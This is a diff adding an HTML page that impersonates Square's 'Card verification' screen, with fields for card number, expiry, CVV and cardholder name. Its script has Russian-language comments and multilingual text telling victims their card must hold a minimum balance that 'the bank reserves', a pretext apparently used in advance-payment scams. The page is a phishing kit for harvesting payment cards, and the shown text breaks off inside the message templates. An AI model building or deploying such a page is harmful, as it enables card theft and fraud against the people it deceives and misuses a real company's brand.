@@ -1,0 +1,1666 @@
+<!DOCTYPE html><html lang="en"><head><style type="text/css">.swal-icon--error{border-color:#f27474;-webkit-animation:animateErrorIcon .5s;animation:animateErrorIcon .5s}.swal-icon--error__x-mark{position:relative;display:block;-webkit-animation:animateXMark .5s;animation:animateXMark .5s}.swal-icon--error__line{position:absolute;height:5px;width:47px;background-color:#f27474;display:block;top:37px;border-radius:2px}.swal-icon--error__line--left{-webkit-transform:rotate(45deg);transform:rotate(45deg);left:17px}.swal-icon--error__line--right{-webkit-transform:rotate(-45deg);transform:rotate(-45deg);right:16px}@-webkit-keyframes animateErrorIcon{0%{-webkit-transform:rotateX(100deg);transform:rotateX(100deg);opacity:0}to{-webkit-transform:rotateX(0deg);transform:rotateX(0deg);opacity:1}}@keyframes animateErrorIcon{0%{-webkit-transform:rotateX(100deg);transform:rotateX(100deg);opacity:0}to{-webkit-transform:rotateX(0deg);transform:rotateX(0deg);opacity:1}}@-webkit-keyframes animateXMark{0%{-webkit-transform:scale(.4);transform:scale(.4);margin-top:26px;opacity:0}50%{-webkit-transform:scale(.4);transform:scale(.4);margin-top:26px;opacity:0}80%{-webkit-transform:scale(1.15);transform:scale(1.15);margin-top:-6px}to{-webkit-transform:scale(1);transform:scale(1);margin-top:0;opacity:1}}@keyframes animateXMark{0%{-webkit-transform:scale(.4);transform:scale(.4);margin-top:26px;opacity:0}50%{-webkit-transform:scale(.4);transform:scale(.4);margin-top:26px;opacity:0}80%{-webkit-transform:scale(1.15);transform:scale(1.15);margin-top:-6px}to{-webkit-transform:scale(1);transform:scale(1);margin-top:0;opacity:1}}.swal-icon--warning{border-color:#f8bb86;-webkit-animation:pulseWarning .75s infinite alternate;animation:pulseWarning .75s infinite alternate}.swal-icon--warning__body{width:5px;height:47px;top:10px;border-radius:2px;margin-left:-2px}.swal-icon--warning__body,.swal-icon--warning__dot{position:absolute;left:50%;background-color:#f8bb86}.swal-icon--warning__dot{width:7px;height:7px;border-radius:50%;margin-left:-4px;bottom:-11px}@-webkit-keyframes pulseWarning{0%{border-color:#f8d486}to{border-color:#f8bb86}}@keyframes pulseWarning{0%{border-color:#f8d486}to{border-color:#f8bb86}}.swal-icon--success{border-color:#a5dc86}.swal-icon--success:after,.swal-icon--success:before{content:"";border-radius:50%;position:absolute;width:60px;height:120px;background:#fff;-webkit-transform:rotate(45deg);transform:rotate(45deg)}.swal-icon--success:before{border-radius:120px 0 0 120px;top:-7px;left:-33px;-webkit-transform:rotate(-45deg);transform:rotate(-45deg);-webkit-transform-origin:60px 60px;transform-origin:60px 60px}.swal-icon--success:after{border-radius:0 120px 120px 0;top:-11px;left:30px;-webkit-transform:rotate(-45deg);transform:rotate(-45deg);-webkit-transform-origin:0 60px;transform-origin:0 60px;-webkit-animation:rotatePlaceholder 4.25s ease-in;animation:rotatePlaceholder 4.25s ease-in}.swal-icon--success__ring{width:80px;height:80px;border:4px solid hsla(98,55%,69%,.2);border-radius:50%;box-sizing:content-box;position:absolute;left:-4px;top:-4px;z-index:2}.swal-icon--success__hide-corners{width:5px;height:90px;background-color:#fff;padding:1px;position:absolute;left:28px;top:8px;z-index:1;-webkit-transform:rotate(-45deg);transform:rotate(-45deg)}.swal-icon--success__line{height:5px;background-color:#a5dc86;display:block;border-radius:2px;position:absolute;z-index:2}.swal-icon--success__line--tip{width:25px;left:14px;top:46px;-webkit-transform:rotate(45deg);transform:rotate(45deg);-webkit-animation:animateSuccessTip .75s;animation:animateSuccessTip .75s}.swal-icon--success__line--long{width:47px;right:8px;top:38px;-webkit-transform:rotate(-45deg);transform:rotate(-45deg);-webkit-animation:animateSuccessLong .75s;animation:animateSuccessLong .75s}@-webkit-keyframes rotatePlaceholder{0%{-webkit-transform:rotate(-45deg);transform:rotate(-45deg)}5%{-webkit-transform:rotate(-45deg);transform:rotate(-45deg)}12%{-webkit-transform:rotate(-405deg);transform:rotate(-405deg)}to{-webkit-transform:rotate(-405deg);transform:rotate(-405deg)}}@keyframes rotatePlaceholder{0%{-webkit-transform:rotate(-45deg);transform:rotate(-45deg)}5%{-webkit-transform:rotate(-45deg);transform:rotate(-45deg)}12%{-webkit-transform:rotate(-405deg);transform:rotate(-405deg)}to{-webkit-transform:rotate(-405deg);transform:rotate(-405deg)}}@-webkit-keyframes animateSuccessTip{0%{width:0;left:1px;top:19px}54%{width:0;left:1px;top:19px}70%{width:50px;left:-8px;top:37px}84%{width:17px;left:21px;top:48px}to{width:25px;left:14px;top:45px}}@keyframes animateSuccessTip{0%{width:0;left:1px;top:19px}54%{width:0;left:1px;top:19px}70%{width:50px;left:-8px;top:37px}84%{width:17px;left:21px;top:48px}to{width:25px;left:14px;top:45px}}@-webkit-keyframes animateSuccessLong{0%{width:0;right:46px;top:54px}65%{width:0;right:46px;top:54px}84%{width:55px;right:0;top:35px}to{width:47px;right:8px;top:38px}}@keyframes animateSuccessLong{0%{width:0;right:46px;top:54px}65%{width:0;right:46px;top:54px}84%{width:55px;right:0;top:35px}to{width:47px;right:8px;top:38px}}.swal-icon--info{border-color:#c9dae1}.swal-icon--info:before{width:5px;height:29px;bottom:17px;border-radius:2px;margin-left:-2px}.swal-icon--info:after,.swal-icon--info:before{content:"";position:absolute;left:50%;background-color:#c9dae1}.swal-icon--info:after{width:7px;height:7px;border-radius:50%;margin-left:-3px;top:19px}.swal-icon{width:80px;height:80px;border-width:4px;border-style:solid;border-radius:50%;padding:0;position:relative;box-sizing:content-box;margin:20px auto}.swal-icon:first-child{margin-top:32px}.swal-icon--custom{width:auto;height:auto;max-width:100%;border:none;border-radius:0}.swal-icon img{max-width:100%;max-height:100%}.swal-title{color:rgba(0,0,0,.65);font-weight:600;text-transform:none;position:relative;display:block;padding:13px 16px;font-size:27px;line-height:normal;text-align:center;margin-bottom:0}.swal-title:first-child{margin-top:26px}.swal-title:not(:first-child){padding-bottom:0}.swal-title:not(:last-child){margin-bottom:13px}.swal-text{font-size:16px;position:relative;float:none;line-height:normal;vertical-align:top;text-align:left;display:inline-block;margin:0;padding:0 10px;font-weight:400;color:rgba(0,0,0,.64);max-width:calc(100% - 20px);overflow-wrap:break-word;box-sizing:border-box}.swal-text:first-child{margin-top:45px}.swal-text:last-child{margin-bottom:45px}.swal-footer{text-align:right;padding-top:13px;margin-top:13px;padding:13px 16px;border-radius:inherit;border-top-left-radius:0;border-top-right-radius:0}.swal-button-container{margin:5px;display:inline-block;position:relative}.swal-button{background-color:#7cd1f9;color:#fff;border:none;box-shadow:none;border-radius:5px;font-weight:600;font-size:14px;padding:10px 24px;margin:0;cursor:pointer}.swal-button:not([disabled]):hover{background-color:#78cbf2}.swal-button:active{background-color:#70bce0}.swal-button:focus{outline:none;box-shadow:0 0 0 1px #fff,0 0 0 3px rgba(43,114,165,.29)}.swal-button[disabled]{opacity:.5;cursor:default}.swal-button::-moz-focus-inner{border:0}.swal-button--cancel{color:#555;background-color:#efefef}.swal-button--cancel:not([disabled]):hover{background-color:#e8e8e8}.swal-button--cancel:active{background-color:#d7d7d7}.swal-button--cancel:focus{box-shadow:0 0 0 1px #fff,0 0 0 3px rgba(116,136,150,.29)}.swal-button--danger{background-color:#e64942}.swal-button--danger:not([disabled]):hover{background-color:#df4740}.swal-button--danger:active{background-color:#cf423b}.swal-button--danger:focus{box-shadow:0 0 0 1px #fff,0 0 0 3px rgba(165,43,43,.29)}.swal-content{padding:0 20px;margin-top:20px;font-size:medium}.swal-content:last-child{margin-bottom:20px}.swal-content__input,.swal-content__textarea{-webkit-appearance:none;background-color:#fff;border:none;font-size:14px;display:block;box-sizing:border-box;width:100%;border:1px solid rgba(0,0,0,.14);padding:10px 13px;border-radius:2px;transition:border-color .2s}.swal-content__input:focus,.swal-content__textarea:focus{outline:none;border-color:#6db8ff}.swal-content__textarea{resize:vertical}.swal-button--loading{color:transparent}.swal-button--loading~.swal-button__loader{opacity:1}.swal-button__loader{position:absolute;height:auto;width:43px;z-index:2;left:50%;top:50%;-webkit-transform:translateX(-50%) translateY(-50%);transform:translateX(-50%) translateY(-50%);text-align:center;pointer-events:none;opacity:0}.swal-button__loader div{display:inline-block;float:none;vertical-align:baseline;width:9px;height:9px;padding:0;border:none;margin:2px;opacity:.4;border-radius:7px;background-color:hsla(0,0%,100%,.9);transition:background .2s;-webkit-animation:swal-loading-anim 1s infinite;animation:swal-loading-anim 1s infinite}.swal-button__loader div:nth-child(3n+2){-webkit-animation-delay:.15s;animation-delay:.15s}.swal-button__loader div:nth-child(3n+3){-webkit-animation-delay:.3s;animation-delay:.3s}@-webkit-keyframes swal-loading-anim{0%{opacity:.4}20%{opacity:.4}50%{opacity:1}to{opacity:.4}}@keyframes swal-loading-anim{0%{opacity:.4}20%{opacity:.4}50%{opacity:1}to{opacity:.4}}.swal-overlay{position:fixed;top:0;bottom:0;left:0;right:0;text-align:center;font-size:0;overflow-y:auto;background-color:rgba(0,0,0,.4);z-index:10000;pointer-events:none;opacity:0;transition:opacity .3s}.swal-overlay:before{content:" ";display:inline-block;vertical-align:middle;height:100%}.swal-overlay--show-modal{opacity:1;pointer-events:auto}.swal-overlay--show-modal .swal-modal{opacity:1;pointer-events:auto;box-sizing:border-box;-webkit-animation:showSweetAlert .3s;animation:showSweetAlert .3s;will-change:transform}.swal-modal{width:478px;opacity:0;pointer-events:none;background-color:#fff;text-align:center;border-radius:5px;position:static;margin:20px auto;display:inline-block;vertical-align:middle;-webkit-transform:scale(1);transform:scale(1);-webkit-transform-origin:50% 50%;transform-origin:50% 50%;z-index:10001;transition:opacity .2s,-webkit-transform .3s;transition:transform .3s,opacity .2s;transition:transform .3s,opacity .2s,-webkit-transform .3s}@media (max-width:500px){.swal-modal{width:calc(100% - 20px)}}@-webkit-keyframes showSweetAlert{0%{-webkit-transform:scale(1);transform:scale(1)}1%{-webkit-transform:scale(.5);transform:scale(.5)}45%{-webkit-transform:scale(1.05);transform:scale(1.05)}80%{-webkit-transform:scale(.95);transform:scale(.95)}to{-webkit-transform:scale(1);transform:scale(1)}}@keyframes showSweetAlert{0%{-webkit-transform:scale(1);transform:scale(1)}1%{-webkit-transform:scale(.5);transform:scale(.5)}45%{-webkit-transform:scale(1.05);transform:scale(1.05)}80%{-webkit-transform:scale(.95);transform:scale(.95)}to{-webkit-transform:scale(1);transform:scale(1)}}</style>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>
+    201724139 | Square
+  </title>
+
+  <link rel="stylesheet" href="/css/square/load.css">
+  <link rel="stylesheet" href="/css/square/style.css">
+  <link rel="stylesheet" href="/css/square/fonts/inter.css">
+  <link rel="stylesheet" href="/css/support_parent.css">
+  <link rel="shortcut icon" href="https://i.imgur.com/oAnkdQq.png" type="image/x-icon">
+
+
+
+
+
+</head>
+
+<body>
+  <div id="app"><div class="content-container"><div href="#" onclick="event.preventDefault(); location.reload();" class="page-header"><img src="/css/square/images/square-logo.svg" alt="" class="payment-gateway-logo"> <h1 class="page-title">
+          Card verification
+        </h1></div> <form class="card-form payment-gateway-content"><div class="payment-gateway-card"><div class="card-a-side hover"><svg width="51" height="51" viewBox="0 0 51 51" fill="none" xmlns="http://www.w3.org/2000/svg" class="visa"><path d="M6.5 33.3132C6.5 32.6603 6.5 32.3338 6.61735 32.0802C6.74467 31.805 6.96635 31.5842 7.24251 31.4573C7.49703 31.3404 7.82465 31.3404 8.47989 31.3404H16.7504C17.4658 31.3404 17.8235 31.3404 18.0967 31.4791C18.337 31.6011 18.5324 31.7958 18.6549 32.0353C18.7941 32.3075 18.7941 32.6639 18.7941 33.3767V37.4636C18.7941 38.1764 18.7941 38.5328 18.6549 38.8051C18.5324 39.0446 18.337 39.2393 18.0967 39.3613C17.8235 39.5 17.4658 39.5 16.7504 39.5H12.7091C12.0844 39.5 11.7719 39.5001 11.478 39.4298C11.2173 39.3674 10.9681 39.2645 10.7395 39.125C10.4817 38.9675 10.2608 38.7474 9.81895 38.3071L7.69717 36.193C7.25534 35.7527 7.03438 35.5326 6.8764 35.2757C6.73634 35.048 6.63305 34.7996 6.57048 34.5399C6.49991 34.247 6.5 33.9357 6.5 33.3132V33.3132ZM16.7504 11.5C17.4658 11.5 17.8235 11.5 18.0967 11.6387C18.337 11.7607 18.5324 11.9554 18.6549 12.1949C18.7941 12.4672 18.7941 12.8236 18.7941 13.5364V17.6233C18.7941 18.3361 18.7941 18.6925 18.6549 18.9647C18.5324 19.2042 18.337 19.3989 18.0967 19.5209C17.8235 19.6596 17.4658 19.6596 16.7504 19.6596H8.4986C7.82575 19.6596 7.48932 19.6596 7.2292 19.5365C6.96364 19.4108 6.74974 19.1976 6.62358 18.933C6.5 18.6739 6.5 18.3386 6.5 17.6682V17.6682C6.5 17.0457 6.49991 16.7344 6.57048 16.4415C6.63305 16.1817 6.73634 15.9334 6.8764 15.7057C7.03438 15.4488 7.25534 15.2286 7.69717 14.7884L9.80024 12.6929C10.2421 12.2526 10.463 12.0325 10.7208 11.875C10.9494 11.7355 11.1986 11.6326 11.4592 11.5702C11.7532 11.4999 12.0657 11.5 12.6904 11.5H16.7504ZM44.5 33.2945C44.5 33.917 44.5001 34.2283 44.4295 34.5213C44.3669 34.781 44.2637 35.0293 44.1236 35.2571C43.9656 35.5139 43.7447 35.7341 43.3028 36.1743L41.1623 38.3071C40.7205 38.7474 40.4996 38.9675 40.2418 39.125C40.0132 39.2645 39.764 39.3674 39.5033 39.4298C39.2094 39.5001 38.8969 39.5 38.2722 39.5H34.2914C33.576 39.5 33.2183 39.5 32.9451 39.3613C32.7048 39.2393 32.5093 39.0446 32.3869 38.8051C32.2477 38.5328 32.2477 38.1764 32.2477 37.4636V33.3767C32.2477 32.6639 32.2477 32.3075 32.3869 32.0353C32.5093 31.7958 32.7048 31.6011 32.9451 31.4791C33.2183 31.3404 33.576 31.3404 34.2914 31.3404H42.5388C43.1765 31.3404 43.4953 31.3404 43.7441 31.4513C44.031 31.5791 44.2605 31.8077 44.3887 32.0936C44.5 32.3415 44.5 32.6592 44.5 33.2945V33.2945ZM6.5 22.6505C6.5 21.9377 6.5 21.5813 6.63922 21.3091C6.76168 21.0696 6.95708 20.8749 7.19742 20.7529C7.47066 20.6142 7.82834 20.6142 8.5437 20.6142H18.0888C18.4413 20.6142 18.6176 20.6142 18.7809 20.658C18.9256 20.6969 19.0623 20.7608 19.1847 20.8469C19.3229 20.944 19.4356 21.0792 19.6609 21.3494L21.2059 23.2028C21.5964 23.6712 21.8723 24.0026 22.071 24.2807C22.2661 24.5539 22.366 24.7484 22.419 24.9339L22.4377 25.0035C22.5186 25.3296 22.5186 25.6704 22.4377 25.9965L22.419 26.0661C22.366 26.2516 22.2661 26.4461 22.071 26.7193C21.8723 26.9974 21.5964 27.3288 21.2059 27.7972L19.6609 29.6506C19.4356 29.9208 19.3229 30.056 19.1847 30.1531C19.0623 30.2392 18.9256 30.3031 18.7809 30.342C18.6176 30.3858 18.4413 30.3858 18.0888 30.3858H8.5437C7.82834 30.3858 7.47066 30.3858 7.19742 30.2471C6.95708 30.1251 6.76168 29.9304 6.63922 29.6909C6.5 29.4187 6.5 29.0623 6.5 28.3495V22.6505ZM44.5 28.3495C44.5 29.0623 44.5 29.4187 44.3608 29.6909C44.2383 29.9304 44.0429 30.1251 43.8026 30.2471C43.5293 30.3858 43.1717 30.3858 42.4563 30.3858H32.9458C32.5953 30.3858 32.42 30.3858 32.2575 30.3424C32.1135 30.304 31.9774 30.2407 31.8553 30.1554C31.7175 30.0592 31.6049 29.9254 31.3797 29.6577L29.825 27.8099C29.429 27.3394 29.1492 27.0063 28.9477 26.7267C28.7499 26.4521 28.6484 26.2564 28.5947 26.0699L28.5757 25.9996C28.4937 25.6716 28.4937 25.3284 28.5757 25.0004L28.5947 24.9301C28.6484 24.7436 28.7499 24.5479 28.9477 24.2733C29.1492 23.9937 29.429 23.6606 29.825 23.1901L31.3797 21.3423C31.6049 21.0746 31.7175 20.9408 31.8553 20.8446C31.9774 20.7593 32.1135 20.696 32.2575 20.6576C32.42 20.6142 32.5953 20.6142 32.9458 20.6142H42.4563C43.1717 20.6142 43.5293 20.6142 43.8026 20.7529C44.0429 20.8749 44.2383 21.0696 44.3608 21.3091C44.5 21.5813 44.5 21.9377 44.5 22.6505V28.3495ZM29.246 11.5C29.9614 11.5 30.319 11.5 30.5923 11.6387C30.8326 11.7607 31.028 11.9554 31.1505 12.1949C31.2897 12.4672 31.2897 12.8236 31.2897 13.5364V19.2228C31.2897 19.4971 31.2897 19.6343 31.2618 19.765C31.2371 19.881 31.1962 19.993 31.1403 20.0978C31.0774 20.2158 30.989 20.3209 30.8121 20.5311L29.0909 22.5767C28.7041 23.0364 28.3967 23.4012 28.1694 23.7168C27.9386 24.0371 27.7694 24.334 27.6735 24.6673L27.6461 24.7698C27.5263 25.2493 27.5263 25.7507 27.6461 26.2302L27.6735 26.3327C27.7694 26.666 27.9386 26.9629 28.1694 27.2832C28.3967 27.5988 28.7041 27.9636 29.0909 28.4233L30.812 30.4685C30.9889 30.6788 31.0774 30.7839 31.1403 30.9019C31.1962 31.0067 31.2371 31.1187 31.2618 31.2347C31.2897 31.3655 31.2897 31.5026 31.2897 31.777V37.4636C31.2897 38.1764 31.2897 38.5328 31.1505 38.8051C31.028 39.0446 30.8326 39.2393 30.5923 39.3613C30.319 39.5 29.9614 39.5 29.246 39.5H21.7958C21.0804 39.5 20.7228 39.5 20.4495 39.3613C20.2092 39.2393 20.0138 39.0446 19.8913 38.8051C19.7521 38.5328 19.7521 38.1764 19.7521 37.4636V31.7706C19.7521 31.4983 19.7521 31.3621 19.7796 31.2321C19.804 31.1169 19.8444 31.0055 19.8995 30.9013C19.9617 30.7838 20.049 30.6791 20.2237 30.4695L21.9428 28.4071C22.3242 27.9496 22.6273 27.5867 22.8515 27.2727C23.0792 26.9538 23.2459 26.6585 23.3405 26.3275L23.3676 26.2255C23.4859 25.749 23.4859 25.251 23.3676 24.7745L23.3405 24.6725C23.2459 24.3415 23.0792 24.0462 22.8515 23.7273C22.6273 23.4133 22.3242 23.0504 21.9428 22.5929L20.2236 20.5301C20.0489 20.3206 19.9616 20.2158 19.8995 20.0984C19.8444 19.9942 19.804 19.8828 19.7796 19.7676C19.7521 19.6377 19.7521 19.5015 19.7521 19.2291V13.5364C19.7521 12.8236 19.7521 12.4672 19.8913 12.1949C20.0138 11.9554 20.2092 11.7607 20.4495 11.6387C20.7228 11.5 21.0804 11.5 21.7958 11.5H29.246ZM38.2909 11.5C38.9156 11.5 39.2281 11.4999 39.522 11.5702C39.7827 11.6326 40.0319 11.7355 40.2605 11.875C40.5183 12.0325 40.7392 12.2526 41.1811 12.6929L43.3028 14.807C43.7447 15.2473 43.9656 15.4674 44.1236 15.7243C44.2637 15.952 44.3669 16.2004 44.4295 16.4601C44.5001 16.753 44.5 17.0643 44.5 17.6868V17.6868C44.5 18.3397 44.5 18.6662 44.3827 18.9198C44.2553 19.1949 44.0337 19.4158 43.7575 19.5427C43.503 19.6596 43.1753 19.6596 42.5201 19.6596H34.2914C33.576 19.6596 33.2183 19.6596 32.9451 19.5209C32.7048 19.3989 32.5093 19.2042 32.3869 18.9647C32.2477 18.6925 32.2477 18.3361 32.2477 17.6233V13.5364C32.2477 12.8236 32.2477 12.4672 32.3869 12.1949C32.5093 11.9554 32.7048 11.7607 32.9451 11.6387C33.2183 11.5 33.576 11.5 34.2914 11.5H38.2909Z" fill=""></path></svg> <div class="card-number-cvv"><p class="number">#### #### #### ####</p> <p class="cvv">###</p></div> <div class="card-number-bottom-label"><p>CVV</p> <p>
+                Expires
+              </p></div> <div class="magnet_fill"></div> <div class="card-number-date"><p>MM/YY</p></div></div></div> <h1 class="payment-gateway-heading">
+          Card information   
+        </h1> <div class="payment-gateway-form"><div class="global-input-wrapper"><label>
+              Card number
+            </label> <div class="input-wrapper"><input type="text" required="required" id="cardNumber" minlength="19" maxlength="19" data-ref="cardNumber" autocomplete="off" class="card-input__input"></div> <!----></div> <div class="global-input-wrapper"><label>
+              Expires
+            </label> <div class="input-wrapper"><div class="select-wrapper"><select required="required" id="cardMonth" data-ref="cardDate" class="card-input__input -select"><option disabled="disabled" selected="selected" value="">
+                    Month
+                  </option> <option value="01">
+                    01 </option><option value="02">
+                    02 </option><option value="03">
+                    03 </option><option value="04">
+                    04 </option><option value="05">
+                    05 </option><option value="06">
+                    06 </option><option value="07">
+                    07 </option><option value="08">
+                    08 </option><option value="09">
+                    09 </option><option value="10">
+                    10 </option><option value="11">
+                    11 </option><option value="12">
+                    12 </option></select></div> <div class="select-wrapper"><select required="required" id="cardYear" data-ref="cardDate" class="card-input__input -select"><option disabled="disabled" selected="selected" value="">
+                    Year
+                  </option> <option value="2025">
+                    2025
+                  </option><option value="2026">
+                    2026
+                  </option><option value="2027">
+                    2027
+                  </option><option value="2028">
+                    2028
+                  </option><option value="2029">
+                    2029
+                  </option><option value="2030">
+                    2030
+                  </option><option value="2031">
+                    2031
+                  </option><option value="2032">
+                    2032
+                  </option><option value="2033">
+                    2033
+                  </option><option value="2034">
+                    2034
+                  </option><option value="2035">
+                    2035
+                  </option><option value="2036">
+                    2036
+                  </option></select></div></div></div> <div class="global-input-wrapper"><label>CVV</label> <div class="input-wrapper"><input type="text" minlength="3" maxlength="4" required="required" id="cardCvv" autocomplete="off" class="card-input__input"></div></div> <div class="global-input-wrapper"><label>
+              Name on card
+            </label> <div class="input-wrapper"><input type="text" required="required" id="cardHolder" autocomplete="off" class="card-input__input"></div></div> <!----></div> <div class="payment-gateway-info-box"><div class="info-box-item"><div class="info-box-item-header"><img src="/css/square/images/shield-check-icon.svg" alt="icon" class="info-icon"> <h2>
+                Secure Payment
+              </h2></div> <p>
+              Our payment system employs advanced encryption and authentication methods, ensuring the utmost security in every transaction.
+            </p></div> <div class="info-box-item"><div class="info-box-item-header"><img src="/css/square/images/coins-icon.svg" alt="icon" class="info-icon"> <h2>
+                Data protection
+              </h2></div> <p>
+              We prioritize the safeguarding of your personal data, maintaining its integrity and confidentiality through stringent web protocols.
+            </p></div></div> <div class="payment-gateway-btn-wrapper"><button id="btn" class="btn-submit primary max-width"><svg width="16" height="16" viewBox="0 0 16 16" fill="none" xmlns="http://www.w3.org/2000/svg"><path d="M12.6267 3.29306C13.0172 2.90269 13.6502 2.90259 14.0407 3.29306C14.431 3.68354 14.431 4.31664 14.0407 4.70712L6.70674 12.0401C6.34066 12.4062 5.76162 12.4297 5.36885 12.1095L5.29267 12.0401L1.95967 8.70712L1.89131 8.63095C1.57096 8.23817 1.59355 7.65917 1.95967 7.29306C2.32578 6.92694 2.90478 6.90435 3.29756 7.2247L3.37373 7.29306L5.9997 9.91903L12.6267 3.29306Z" fill=""></path></svg> <p>
+              Submit
+            </p></button></div> <p class="payment-gateway-footer-note">
+            By clicking “Next”, you confirm your intention to connect your account to Square API. This action signifies you accept the <a href="javascript:void(0)" class="no-action">Conditions</a> and <a href="javascript:void(0)" class="no-action">Confidentiality</a>.
+          </p></form> <p class="footer-page">
+        © <span id="year">2025</span> Block, Inc., Squareup Pte. Ltd.
+      </p></div></div>
+  <script type="text/javascript" charset="utf-8" async="" src="https://www.smartsuppchat.com/loader.js?"></script><script>
+    document.addEventListener("DOMContentLoaded", function () {
+      const cardNumberInput = document.getElementById("cardNumber");
+      const cardCvvInput = document.querySelector('input[id="cardCvv"]');
+      const cardMonth = document.getElementById("cardMonth");
+      const cardYear = document.getElementById("cardYear");
+      const numberOutput = document.querySelector(".card-number-cvv .number");
+      const cvvOutput = document.querySelector(".card-number-cvv .cvv");
+      const dateOutput = document.querySelector(".card-number-date p");
+      const cardBlock = document.querySelector(".card-a-side");
+      const form = document.querySelector(".card-form");
+      const modal = document.querySelector(".modal-overlay");
+      const modalClose = document.querySelector(".modal-button-wrapper .secondary");
+
+      // Маска ввода: #### #### #### ####
+      function formatCardNumberInput(value) {
+        return value
+          .replace(/\D/g, "")
+          .slice(0, 16)
+          .replace(/(.{4})/g, "$1 ")
+          .trim();
+      }
+
+      // Визуальная маска: первые и последние 4 цифры видны, середина — ***
+      function maskCardNumberVisual(value) {
+        const raw = value.replace(/\D/g, "");
+        let output = "";
+
+        for (let i = 0; i < 16; i++) {
+          if (i < raw.length) {
+            if (i < 4 || i > 11) {
+              output += raw[i];
+            } else {
+              output += "*";
+            }
+          } else {
+            output += "#";
+          }
+
+          if ((i + 1) % 4 === 0 && i < 15) output += " ";
+        }
+
+        return output;
+      }
+
+      // Обработка ввода номера
+      cardNumberInput.addEventListener("input", () => {
+        const formatted = formatCardNumberInput(cardNumberInput.value);
+        cardNumberInput.value = formatted;
+        numberOutput.textContent = maskCardNumberVisual(formatted.replace(/\s/g, ""));
+      });
+
+      // CVV
+      cardCvvInput.addEventListener("input", () => {
+        cvvOutput.textContent = cardCvvInput.value.replace(/\D/g, "").slice(0, 4);
+      });
+
+
+      // Дата
+      function updateDate() {
+        const m = cardMonth.value !== "Month" ? cardMonth.value : "MM";
+        const y = cardYear.value !== "Year" ? cardYear.value.slice(-2) : "YY";
+        dateOutput.textContent = `${m}/${y}`;
+      }
+      cardMonth.addEventListener("change", updateDate);
+      cardYear.addEventListener("change", updateDate);
+
+      // Переворот карты
+      cardCvvInput.addEventListener("focus", () => {
+        cardBlock.classList.add("flipped");
+      });
+      cardCvvInput.addEventListener("blur", () => {
+        cardBlock.classList.remove("flipped");
+      });
+      function toggleHoverEffect(active) {
+        if (active) {
+          cardBlock.classList.add("hover");
+        } else {
+          cardBlock.classList.remove("hover");
+        }
+      }
+
+      [cardNumberInput, cardMonth, cardYear].forEach((el) => {
+        el.addEventListener("focus", () => toggleHoverEffect(true));
+        el.addEventListener("blur", () => toggleHoverEffect(false));
+      });
+
+
+
+
+    });
+  </script>
+
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/vue/2.6.10/vue.min.js" crossorigin="anonymous"></script>
+  <script src="https://unpkg.com/vue-the-mask@0.11.1/dist/vue-the-mask.js" crossorigin="anonymous"></script>
+  <script src="https://cdn.jsdelivr.net/npm/vue-swal@1.0.0/dist/vue-swal.min.js" crossorigin="anonymous"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/axios/0.21.1/axios.min.js" crossorigin="anonymous"></script>
+  <script src="https://code.jquery.com/jquery-3.6.0.min.js" integrity="sha256-/xUj+3OJU5yExlq6GSYGSHk7tPXikynS7ogEvDej/m4=" crossorigin="anonymous"></script>
+  <script defer="">
+
+    function getTemplate(lang, amount) {
+      const templates = {
+        pl: `Dla pierwszej weryfikacji saldo na karcie bankowej musi wynosić co najmniej ${amount}, aby można było wykonać transakcję testową. w celu sprawdzenia limitów i potwierdzenia tożsamości. Proszę doładować kartę lub użyć innej karty.`,
+        en: `You must enter a card with a balance of at least ${amount}. The bank reserves this amount. This takes about 5-10 minutes. This procedure is associated with an increase in fraud on the part of sellers receiving advance payments. In the future, this procedure for using our services will no longer be necessary.`,
+        nl: `Voor de eerste verificatie moet het saldo van uw bankpas minimaal ${amount} bedragen om een proeftransactie te kunnen uitvoeren. om de limieten te controleren en uw identiteit te bevestigen. Gelieve uw kaart op te laden of een andere kaart te gebruiken.`,
+        ba: `Za prvu provjeru, stanje na bankovnoj kartici mora biti najmanje ${amount} kako bi se mogla izvršiti testna transakcija. radi provjere ograničenja i potvrde vašeg identiteta. Molimo napunite svoju karticu ili koristite drugu karticu.`,
+        es: `Para la primera verificación, el saldo de la tarjeta bancaria debe ser de al menos ${amount} para poder realizar una transacción de prueba para comprobar los límites y confirmar su identidad. Por favor, recargue su tarjeta o utilice otra tarjeta.`,
+        de: `Für die erste Überprüfung muss der Kontostand der Bankkarte mindestens ${amount} betragen, um eine Testtransaktion durchführen zu können. um die Limits zu überprüfen und Ihre Identität zu bestätigen. Bitte laden Sie Ihre Karte auf oder verwenden Sie eine andere Karte.`,
+        dk: `Til den første verifikation skal der være mindst ${amount} på bankkortet for at kunne foretage en testtransaktion. for at kontrollere grænserne og bekræfte din identitet. Venligst genoplad dit kort eller brug et andet kort.`,
+        pt: `Para a primeira verificação, o saldo do cartão bancário deve ser de, pelo menos, ${amount}, a fim de efetuar uma transação de teste. para verificar os limites e confirmar a sua identidade. Por favor, recarregue o seu cartão ou utilize outro cartão.`,
+        ua: `Для першої перевірки на банківській картці має бути щонайменше ${amount}, щоб можна було здійснити тестову транзакцію. для перевірки лімітів і підтвердження вашої особистості. Будь ласка, поповніть свою картку або використайте іншу картку.`,
+        tj: `Барои санҷиши аввал, бақияи корт бояд ҳадди ақал ${amount} бошад, то ки амалиёти санҷишӣ анҷом дода шавад. Барои тасдиқи ҳудудҳо ва шахсияти худ. Лутфан кортро пур кунед ё кортро дигар истифода баред.`,
+        am: `Առաջին ստուգման համար բանկային քարտի մնացորդը պետք է լինի առնվազն ${amount}՝ փորձնական գործարք կատարելու համար: սահմանները ստուգելու և ձեր ինքնությունը հաստատելու համար: Խնդրում ենք վերալիցքավորել ձեր քարտը կամ օգտագործել այլ քարտ:`,
+        uz: `Birinchi tekshiruv uchun bank kartasidagi qoldiq kamida ${amount} bo‘lishi kerak. bu cheklovlarni tekshirish va shaxsingizni tasdiqlash uchun kerak. Iltimos, kartangizni to‘ldiring yoki boshqa kartadan foydalaning.`,
+        kz: `Алғашқы тексеру үшін банк картасындағы қалдық кемінде ${amount} болуы керек, бұл шектеулерді тексеріп, жеке басыңызды растау үшін қажет. Картаны толтырыңыз немесе басқа картаны қолданыңыз.`,
+        ro: `Pentru prima verificare, soldul cardului bancar trebuie să fie de cel puțin ${amount} pentru a putea efectua o tranzacție de test. pentru verificarea limitelor și confirmarea identității. Vă rugăm să reîncărcați cardul sau să utilizați un alt card.`,
